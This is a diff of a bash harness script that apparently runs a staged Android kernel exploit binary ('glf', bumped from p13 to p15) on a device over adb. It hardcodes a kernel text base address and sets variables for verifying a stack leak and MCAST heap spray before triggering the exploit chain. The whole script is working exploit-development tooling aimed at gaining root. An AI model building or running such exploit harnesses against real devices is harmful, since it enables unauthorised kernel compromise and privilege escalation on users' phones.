@@ -1,6 +1,6 @@
 #!/bin/bash
 # 阶段1（不触发链）：只验证 stack 泄漏是否可靠 + MCAST 喷涂是否落地。设备应存活，可反复跑。
-ADB="adb -s 192.168.31.142:5555"; BIN=${BIN:-/data/deepseek_harness_projects/dsh-go-repos/tmp/root/bin/glf.p13}
+ADB="adb -s 192.168.31.142:5555"; BIN=${BIN:-/data/deepseek_harness_projects/dsh-go-repos/tmp/root/bin/glf.p15}
 ENVS="G12_TEXT_BASE=0xffffff8008080000 G12_LEAK_VERIFY=1 G12_W_TIMEOUT_MS=2000 G12_W_TIMEOUT_ABS=1 G12_RQ_DELAY_MS=50 G12_CLEAN1=1 G12_PARK_FOREVER=1 G12_FX2_UID=1 G12_PARK_SPIN=1 G12_SKIP_SLIDE=1 G12_MARK_SD=1"
 wait_up(){ for i in $(seq 1 60); do timeout 8 $ADB connect 192.168.31.142:5555 >/dev/null 2>&1
   U=$(timeout 8 $ADB shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r'); [ -n "$U" ] && { echo "$U"; return 0; }; sleep 10; done; return 1; }
